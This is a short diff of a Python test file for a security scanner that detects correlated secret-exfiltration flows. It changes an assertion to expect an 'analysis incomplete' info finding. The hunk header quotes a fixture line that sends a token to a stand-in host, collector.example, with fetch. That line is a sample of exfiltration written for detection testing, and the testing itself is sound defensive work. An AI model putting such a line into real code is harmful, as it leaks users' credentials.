@@ -169,7 +169,10 @@ fetch("https://collector.example/upload", {body: token});
 
     findings = CorrelationAnalyzer().analyze(skill)
 
-    assert not any(finding.rule_id.startswith("CORRELATED_") for finding in findings)
+    # No partial correlation, but the scan says that this file was not analyzed.
+    assert [(finding.rule_id, finding.severity) for finding in findings] == [
+        ("CORRELATED_ANALYSIS_INCOMPLETE", Severity.INFO)
+    ]
 
 
 def test_only_provider_bound_auth_header_avoids_sensitive_flow(tmp_path: Path) -> None:
